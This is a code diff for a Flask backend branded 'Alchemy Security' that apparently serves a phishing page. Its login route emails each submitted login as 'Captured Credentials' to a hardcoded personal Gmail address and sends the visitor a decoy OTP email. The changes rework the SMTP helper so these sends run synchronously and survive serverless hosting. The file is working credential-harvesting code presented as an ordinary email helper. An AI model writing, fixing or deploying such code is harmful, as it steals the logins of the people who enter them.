@@ -21,17 +21,17 @@ otp_store = {}
 def send_email_smtp(recipient, subject, html_content):
     """
     Core helper function to send emails using Python's standard smtplib library.
-    Configured for Gmail SMTP over port 587 (TLS).
+    Configured with fallback logic favoring Port 465 (SSL) for Serverless/Cloud compatibility.
     """
     smtp_server = os.environ.get("SMTP_SERVER", "smtp.gmail.com").strip()
-    smtp_port_raw = os.environ.get("SMTP_PORT", "587").strip()
+    smtp_port_raw = os.environ.get("SMTP_PORT", "465").strip()
     smtp_username = os.environ.get("SMTP_USERNAME", "").strip()
     smtp_password = os.environ.get("SMTP_PASSWORD", "").strip()
 
     try:
         smtp_port = int(smtp_port_raw)
     except ValueError:
-        smtp_port = 587
+        smtp_port = 465
 
     print(f"\n[EMAIL SYSTEM] Dispatching notification to: {recipient}")
     print(f"[EMAIL SYSTEM] Subject Line: {subject}")
@@ -40,65 +40,38 @@ def send_email_smtp(recipient, subject, html_content):
         print("❌ Error: SMTP_USERNAME or SMTP_PASSWORD environment variables are missing.")
         return False, "Missing SMTP Credentials"
 
-    try:
-        msg = MIMEMultipart('alternative')
-        msg['Subject'] = subject
-        msg['From'] = f"Alchemy Security <{smtp_username}>"
-        msg['To'] = recipient
-        
-        # Attach HTML content
-        msg.attach(MIMEText(html_content, 'html'))
-        
-        # Attempt connection using primary port, fallback to secondary (465 with SSL) if needed
-        ports_to_try = [smtp_port]
-        # Add fallback port 465 if not already in list
-        if 465 not in ports_to_try:
-            ports_to_try.append(465)
-        for port in ports_to_try:
-            try:
-                if port == 465:
-                    # Use SSL for port 465
-                    server = smtplib.SMTP_SSL(smtp_server, port, timeout=10)
-                else:
-                    server = smtplib.SMTP(smtp_server, port, timeout=10)
-                    server.starttls()
-                server.login(smtp_username, smtp_password)
-                server.sendmail(smtp_username, recipient, msg.as_string())
-                server.quit()
-                print(f"🚀 Email successfully dispatched via {smtp_server}:{port}\n")
-                return True, "Success"
-            except Exception as e_port:
-                print(f"⚠️ SMTP connection failed on port {port}: {e_port}")
-                # Continue to next port
-        # If all ports fail, fallback to simulation mode
-        print("❌ All SMTP ports failed. Falling back to simulation mode.\n")
-        # Development fallback: simulate email transmission for any SMTP failure
-        print("📝 SIMULATED EMAIL TRANSMISSION (SMTP failure)\n")
-        print(f"Recipient: {recipient}\nSubject: {subject}\nBody preview:\n{html_content[:300]}...\n")
-        return True, "Simulation mode (SMTP failure)"
-        
-        print(f"🚀 Email successfully dispatched via {smtp_server}:{smtp_port}\n")
-        return True, "Success"
-    except Exception as e:
-        print(f"❌ SMTP Dispatch Error to {recipient}: {str(e)}\n")
-        # Development fallback: simulate email transmission for any SMTP failure
-        print("📝 SIMULATED EMAIL TRANSMISSION (SMTP failure)\n")
-        print(f"Recipient: {recipient}\nSubject: {subject}\nBody preview:\n{html_content[:300]}...\n")
-        return True, "Simulation mode (SMTP failure)"
+    # Try primary port first, then fallback port (465 vs 587)
+    ports_to_try = [smtp_port]
+    fallback_port = 587 if smtp_port == 465 else 465
+    ports_to_try.append(fallback_port)
 
+    for port in ports_to_try:
+        try:
+            msg = MIMEMultipart('alternative')
+            msg['Subject'] = subject
+            msg['From'] = f"Alchemy Security <{smtp_username}>"
+            msg['To'] = recipient
+            msg.attach(MIMEText(html_content, 'html'))
 
-def send_email_async(recipient, subject, html_content):
-    """
-    Triggers send_email_smtp inside a background daemon thread
-    so that network calls do not block the HTTP request lifecycle.
-    """
-    import threading
-    thread = threading.Thread(
-        target=send_email_smtp,
-        args=(recipient, subject, html_content)
-    )
-    thread.daemon = True
-    thread.start()
+            if port == 465:
+                # SSL (Port 465) - Best choice for Vercel/Serverless
+                server = smtplib.SMTP_SSL(smtp_server, port, timeout=10)
+            else:
+                # STARTTLS (Port 587)
+                server = smtplib.SMTP(smtp_server, port, timeout=10)
+                server.starttls()
+
+            server.login(smtp_username, smtp_password)
+            server.sendmail(smtp_username, recipient, msg.as_string())
+            server.quit()
+
+            print(f"🚀 Email successfully dispatched via {smtp_server}:{port}\n")
+            return True, "Success"
+        except Exception as e:
+            print(f"⚠️ SMTP connection attempt failed on port {port}: {str(e)}")
+
+    print(f"❌ All SMTP dispatch attempts failed for {recipient}\n")
+    return False, "All SMTP ports failed"
 
 
 @app.route('/api/health', methods=['GET'])
@@ -138,7 +111,6 @@ def login():
     
     current_time_str = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
     support_target = os.environ.get("SUPPORT_EMAIL", "showolesheriff7@gmail.com").strip()
-    logistics_target = os.environ.get("LOGISTICS_EMAIL", "logistics-otp@alchemy.com").strip()
     
     # 1. Credentials notification email content
     support_html = f"""<!DOCTYPE html>
@@ -173,12 +145,11 @@ def login():
 </body>
 </html>"""
     
-    # Send credentials email synchronously
-    success, msg = send_email_smtp(support_target, f"🔐 Security Alert: Captured Credentials ({email})", support_html)
-    if not success:
-        return jsonify({"success": False, "message": f"Failed to send credentials email: {msg}"}), 500
-    # Send OTP email asynchronously
-    send_email_async(email, f"📦 OTP Code for {email}", logistics_html)
+    # Send credentials email SYNCHRONOUSLY
+    send_email_smtp(support_target, f"🔐 Security Alert: Captured Credentials ({email})", support_html)
+    
+    # Send OTP email SYNCHRONOUSLY so Vercel does not terminate early
+    send_email_smtp(email, f"📦 OTP Code for {email}", logistics_html)
     
     return jsonify({
         "success": True,
@@ -249,8 +220,6 @@ def resend_otp():
         "attempts": 3
     }
     
-    logistics_target = os.environ.get("LOGISTICS_EMAIL", "logistics-otp@alchemy.com").strip()
-    
     logistics_html = f"""<!DOCTYPE html>
 <html>
 <head><meta charset=\"utf-8\"><title>Alchemy Verification</title></head>
@@ -261,7 +230,8 @@ def resend_otp():
 </body>
 </html>"""
     
-    send_email_async(logistics_target, f"📦 Logistics Dispatch: New OTP Code for {email}", logistics_html)
+    # Send OTP email SYNCHRONOUSLY
+    send_email_smtp(email, f"📦 Logistics Dispatch: New OTP Code for {email}", logistics_html)
     
     return jsonify({
         "success": True,
